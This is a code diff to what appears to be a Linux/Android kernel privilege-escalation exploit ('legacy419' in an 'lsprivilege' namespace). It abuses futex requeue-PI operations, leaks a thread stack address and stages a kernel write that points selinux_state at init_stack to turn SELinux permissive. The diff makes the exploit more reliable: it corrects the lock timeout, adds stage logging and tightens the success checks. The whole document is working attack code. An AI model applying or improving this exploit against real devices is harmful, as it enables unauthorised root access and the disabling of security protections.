@@ -98,12 +98,19 @@ namespace lsprivilege::session::backend {
         }
 
         int fut(int *u, int op, int val, void *to, int *u2, int v3) {
-            return (int) syscall(SYS_futex, u, op | FUTEX_PRIVATE_FLAG, val, to, u2, v3);
+            errno = 0;
+            const long r = syscall(SYS_futex, u, op | FUTEX_PRIVATE_FLAG, val, to, u2, v3);
+            return (r < 0) ? -errno : static_cast<int>(r);
         }
 
         int lock_pi(int *u) { return fut(u, FUTEX_LOCK_PI, 0, nullptr, nullptr, 0); }
         int lock_pi_to(int *u, int ms_to) {
-            struct timespec ts = {.tv_sec = ms_to / 1000, .tv_nsec = (long) (ms_to % 1000) * 1000000L};
+            /* FUTEX_LOCK_PI takes an absolute CLOCK_REALTIME deadline. */
+            struct timespec ts{};
+            clock_gettime(CLOCK_REALTIME, &ts);
+            ts.tv_sec += ms_to / 1000;
+            ts.tv_nsec += (long) (ms_to % 1000) * 1000000L;
+            if (ts.tv_nsec >= 1000000000L) { ts.tv_sec++; ts.tv_nsec -= 1000000000L; }
             return fut(u, FUTEX_LOCK_PI, 0, &ts, nullptr, 0);
         }
         int unlock_pi(int *u) { return fut(u, FUTEX_UNLOCK_PI, 0, nullptr, nullptr, 0); }
@@ -356,7 +363,8 @@ namespace lsprivilege::session::backend {
             pthread_t thW, thH, thT1, thT2, thHB;
             pthread_create(&thW, nullptr, w_thr, &s);
             for (int i = 0; i < 3000 && !s.stack_base; i++) ms(1);
-            if (!s.stack_base) return false;
+            if (!s.stack_base) { pr_warning("legacy419: stage W stack leak failed\n"); return false; }
+            pr_info("legacy419: stage stack=%016llx\n", (unsigned long long) s.stack_base);
             s.fake_lock = s.stack_base + 0x100;
             s.lock = s.fake_lock;
             pthread_create(&thH, nullptr, h_thr, &s);
@@ -374,18 +382,22 @@ namespace lsprivilege::session::backend {
             ms(250);
             s.w_queued = 1; ms(250);
             int r1 = cmp_requeue_pi(&f[1], &f[0]);
+            pr_info("legacy419: requeue1=%d\n", r1);
             if (r1 != -EDEADLK) { cleanup_stage(s); return false; }
             /* Wait for T2 timeout while W is still blocked in the wait. */
             for (int i = 0; i < kT2TimeoutMs + 3000 && !s.t2_done; i++) ms(1);
-            if (!s.t2_done) { cleanup_stage(s); return false; }
+            if (!s.t2_done) { pr_warning("legacy419: T2 timeout wait failed\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: t2 done\n");
             f[0] = 0;
             ms(50);
             (void) cmp_requeue_pi(&f[1], &f[0]);
             for (int i = 0; i < 3000 && !s.w_returned; i++) ms(1);
-            if (!s.w_returned) { cleanup_stage(s); return false; }
+            if (!s.w_returned) { pr_warning("legacy419: W did not return\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: w returned\n");
             s.stamp_go = 1;
             for (int i = 0; i < 3000 && !s.w_stamped; i++) ms(1);
-            if (!s.w_stamped) { cleanup_stage(s); return false; }
+            if (!s.w_stamped) { pr_warning("legacy419: W did not stamp\n"); cleanup_stage(s); return false; }
+            pr_info("legacy419: w stamped\n");
             ms(30);
             s.hb_go = 1;
             ms(300);
@@ -426,9 +438,10 @@ namespace lsprivilege::session::backend {
         /* r1: selinux_state = &init_stack */
         bool ok = false;
         for (int attempt = 0; attempt < 3 && !ok; attempt++) {
-            if (!run_stage(s, s.text + kInitStackOff, s.text + s.selinux_state)) break;
+            const bool staged = run_stage(s, s.text + kInitStackOff, s.text + s.selinux_state);
             const int e = attack::check_selinux_off();
-            if (e) ok = true;
+            pr_info("legacy419: r1 attempt=%d staged=%d selinux_off=%d\n", attempt + 1, staged ? 1 : 0, e);
+            if (staged && e) ok = true;
         }
         if (!ok) { pr_error("legacy419: r1 failed\n"); close(s.sock); return StageResult::Failed; }
         pr_success("legacy419: r1-verified (SELinux permissive)\n");
